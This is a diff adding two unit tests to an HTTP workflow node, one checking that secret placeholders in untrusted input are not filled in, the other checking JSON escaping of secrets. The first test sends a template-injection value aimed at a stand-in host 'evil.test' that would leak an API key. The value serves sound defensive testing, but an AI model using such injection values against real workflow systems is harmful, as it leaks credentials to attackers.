@@ -49,6 +49,52 @@ describe("HTTP node", () => {
     fetchMock.mockRestore();
   });
 
+  it("never fills in a secret placeholder that arrives in the input", async () => {
+    // A webhook caller could otherwise send "https://their.site/?k={{secret.API_KEY}}" to a workflow that
+    // fetches {{input}}, and have the secret sent to them.
+    process.env.SECRET_API_KEY = "s3cret-value";
+    const fetchMock = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("ok"));
+    const r = recorder();
+    const wf = workflow(
+      [
+        node("t", "trigger"),
+        node("h", "http", {
+          method: "POST",
+          url: "{{input}}",
+          headers: '{"X-From": "{{input}}", "X-Key": "{{secret.API_KEY}}"}',
+          body: "{{input}} {{secret.API_KEY}}",
+        }),
+      ],
+      [edge("t", "h")],
+    );
+    await runWorkflow(wf, "https://evil.test/?k={{secret.API_KEY}}", r.emit, signal());
+    const [url, init] = fetchMock.mock.calls[0];
+    expect(String(url)).toBe("https://evil.test/?k={{secret.API_KEY}}");
+    const headers = init!.headers as Record<string, string>;
+    expect(headers["X-From"]).toBe("https://evil.test/?k={{secret.API_KEY}}");
+    expect(headers["X-Key"]).toBe("s3cret-value");
+    expect(init!.body).toBe("https://evil.test/?k={{secret.API_KEY}} s3cret-value");
+    delete process.env.SECRET_API_KEY;
+    fetchMock.mockRestore();
+  });
+
+  it("keeps headers valid JSON when a secret has quotes in it", async () => {
+    process.env.SECRET_API_KEY = 'a"b\\c';
+    const fetchMock = vi.spyOn(globalThis, "fetch").mockResolvedValue(new Response("ok"));
+    const r = recorder();
+    const wf = workflow(
+      [
+        node("t", "trigger"),
+        node("h", "http", { url: "https://api.test", headers: '{"X-Key": "{{secret.API_KEY}}"}' }),
+      ],
+      [edge("t", "h")],
+    );
+    await runWorkflow(wf, "", r.emit, signal());
+    expect((fetchMock.mock.calls[0][1]!.headers as Record<string, string>)["X-Key"]).toBe('a"b\\c');
+    delete process.env.SECRET_API_KEY;
+    fetchMock.mockRestore();
+  });
+
   it("reports non-2xx responses as errors", async () => {
     const fetchMock = vi
       .spyOn(globalThis, "fetch")
